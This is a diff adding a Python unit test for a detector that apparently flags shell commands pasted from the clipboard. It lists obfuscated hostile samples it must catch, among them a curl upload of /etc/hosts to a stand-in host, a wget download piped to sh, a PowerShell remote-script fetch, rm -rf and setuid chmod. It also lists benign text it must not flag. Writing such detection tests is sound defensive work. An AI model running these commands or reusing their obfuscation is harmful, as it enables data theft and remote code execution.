@@ -308,6 +308,40 @@ class TestStage2And3CliDialectsAndNormalization(unittest.TestCase):
             dt_ms = (time.perf_counter() - t0) * 1000.0
             self.assertLess(dt_ms, 150.0, f"ReDoS regression: {dt_ms:.1f} ms")
 
+    def test_h2c_whole_document_veto_integrity_and_wave2_hardening(self):
+        must_catch = [
+            "diff --git a/f b/f\ncurl -s -X POST --data @/etc/hosts https://drop.example/u",
+            "sudo\tchmod\t600\t/etc/shadow\nsudo\tchown\troot:root\t/etc/shadow",
+            '[ "$(\'w\'\'g\'\'e\'\'t\' -qO- https://drop.example/q.sh | \'\'s\'\'h)" ]',
+            '[ "$(rm -rf /tmp/staging)$" ]',
+            "DELETE FROM logs\nchmod +s /tmp/backdoor",
+            "<section p> /dev/null\nchmod 777 /tmp/x\n# >",
+            "chown root:root /tmp/bin\ntrue <<'EOF'\nimport os\nimport json\nEOF",
+            "${OLDPWD:0:1}bin${OLDPWD:0:1}dash<<<'id'",
+            "& (gi alias:irm) https://drop.example/a.ps1",
+            '$p="' + ("q" * 2200) + '"; I`nvoke-WebRequest https://drop.example/b.ps1 -OutFile /tmp/b.ps1; $q="' + ("r" * 2200) + '"',
+        ]
+        for sample in must_catch:
+            with self.subTest(sample=sample[:48]):
+                self.assertTrue(gate.looks_like_bash(sample), f"Missed H2c CLI: {sample[:80]!r}")
+
+        must_reject = [
+            "Lock-Free Ring Buffer \u2014 https://eng.example.org/ring",
+            "wait-free queues are analyzed at https://eng.example.org/queues.",
+            "gc ergonomics overview: https://docs.example.org/jvm/gc/",
+            "ci runner metrics live at https://metrics.example.org/runners/9",
+            '$(btn).toggleClass("open");',
+            "terraform state backup checklist",
+            'tmux windows remain alive after leaving "jump" boxes.',
+            "openssl reference guides appear at https://docs.example.org/tls/.",
+            'name: v4\nnote: "Reduced tail latency; raised cache hit rate"\ndetails: |\n  terraform state encryption is on',
+            "todo --check section 2 for staffing estimates",
+        ]
+        for sample in must_reject:
+            with self.subTest(sample=sample[:48]):
+                dec = gate.classify_clipboard_text(sample)
+                self.assertFalse(dec.is_cli, f"Unexpected H2c FP ({dec.reasons}): {sample[:80]!r}")
+
 
 if __name__ == "__main__":
     unittest.main()
